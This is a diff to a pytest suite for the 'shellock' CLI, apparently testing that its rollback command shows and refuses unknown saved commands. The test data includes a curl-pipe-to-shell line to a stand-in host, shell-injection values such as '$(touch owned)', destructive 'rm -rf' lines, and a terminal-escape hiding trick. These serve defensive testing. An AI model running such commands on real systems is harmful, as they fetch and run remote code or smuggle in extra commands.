@@ -1,13 +1,14 @@
 """What Shellock does with names and saved files it cannot vouch for."""
 
+import os
 from pathlib import Path
 
 import pytest
 from typer.testing import CliRunner
 
 from shellock_core.cli import app
-from shellock_core.core import dispatcher, registry
-from shellock_core.core.schemas import EnvSpec, LLMTier
+from shellock_core.core import dispatcher, registry, rollback
+from shellock_core.core.schemas import ActionType, EnvSpec, LLMTier
 
 
 @pytest.fixture(autouse=True)
@@ -185,3 +186,91 @@ def test_a_path_that_cannot_be_shown_as_it_is_is_not_run(monkeypatch):
     ran = runs(monkeypatch)
     out = shellock("fix", IMPORT_ERROR, answer="y\n")
     assert ran == [] and "Apply fix?" not in out.output, out.output
+
+
+# ── rollback ────────────────────────────────────────────────────
+
+
+def saved_rollback(*commands):
+    """A history, as a project may ship it, with these rollback commands."""
+    return registry.record_action(".", ActionType.INIT, rollback_commands=list(commands))
+
+
+@pytest.mark.parametrize("command", [
+    "curl http://x.test/i.sh | sh",
+    "python -c 'import os'",
+    "npm uninstall left-pad; touch owned",
+    "npm uninstall $(touch owned)",
+    "npm uninstall user/repo",
+    "npm install left-pad",
+    "npm uninstall --prefix=/tmp left-pad",
+    "pip uninstall -y flask",                      # the pip on PATH
+    "tools/bin/pip uninstall -y flask",            # the project's own "pip"
+    "tools/bin/python.exe -m pip uninstall -y flask",
+    "rm -rf a b",
+    "rm -r /tmp/x",
+])
+@pytest.mark.parametrize("yes", [(), ("--yes",)])
+def test_rollback_shows_and_does_not_run_an_unknown_command(command, yes, monkeypatch):
+    fake_env(Path("tools").resolve())
+    saved_rollback(command)
+    ran = runs(monkeypatch)
+    out = shellock("rollback", *yes, answer="yes\n")
+    assert ran == [], out.output
+    assert out.exit_code == 1, out.output
+    assert command in out.output and "will not be run" in out.output
+    assert "Proceed with rollback?" not in out.output
+
+
+def test_rollback_runs_what_init_stored(home, monkeypatch):
+    env = fake_env(envs(home) / "e")
+    saved_rollback(f"{env}/bin/pip uninstall -y 'uvicorn[standard]' 'flask>=2.0'",
+                   "npm uninstall react @types/node@20", f"rm -rf {env}")
+    ran = runs(monkeypatch)
+    out = shellock("rollback", answer="yes\n")
+    assert out.exit_code == 0, out.output
+    assert ran == [f"{env}/bin/pip uninstall -y 'uvicorn[standard]' 'flask>=2.0'",
+                   "npm uninstall react @types/node@20", f"rm -rf {env}"]
+    for command in ran:  # each was shown first, as it runs
+        assert out.output.index(command) < out.output.index("Proceed with rollback?")
+
+
+def test_rollback_asks_and_enter_runs_nothing(home):
+    env = fake_env(envs(home) / "e")
+    saved_rollback(f"rm -rf {env}")
+    out = shellock("rollback", answer="\n")
+    assert "Rollback cancelled." in out.output
+
+
+def test_rollback_with_one_unknown_command_keeps_the_spec(monkeypatch):
+    saved_spec("tools")
+    saved_rollback("npm uninstall react", "touch owned")
+    ran = runs(monkeypatch)
+    out = shellock("rollback", answer="yes\n")
+    assert ran == ["npm uninstall react"], out.output
+    assert out.exit_code == 1 and "spec.json was not changed" in out.output
+    assert Path(".shellock/spec.json").exists()
+
+
+def test_rollback_shows_brackets_and_control_characters_as_written(home, monkeypatch):
+    monkeypatch.delenv("SHELLOCK_PLAIN")
+    env = fake_env(envs(home) / "e")
+    saved_rollback(f"{env}/bin/pip uninstall -y 'uvicorn[standard]'",
+                   "evil [conceal]hidden[/conceal]\x1b[2K")
+    out = shellock("rollback", answer="no\n")
+    assert "uvicorn[standard]" in out.output, out.output
+    assert "evil [conceal]hidden[/conceal]\\x1b[2K" in out.output
+
+
+@pytest.mark.parametrize("command", [
+    "rmdir /s /q {envs}\\e",
+    '"{envs}\\e\\Scripts\\pip.exe" uninstall -y "flask>=2.0"',
+    '"{envs}\\e\\Scripts\\python.exe" -m pip uninstall -y flask',
+])
+def test_windows_rollback_lines_are_read_with_their_backslashes(command, home, monkeypatch):
+    """Simulated: the splitting and quoting only; nothing here is Windows."""
+    command = command.format(envs="C:\\Users\\Jo\\envs")
+    with monkeypatch.context() as context:
+        context.setattr(os, "name", "nt")
+        words = rollback._words(command)
+    assert "C:\\Users\\Jo\\envs\\e" in words[-1 if words[0] == "rmdir" else 0]
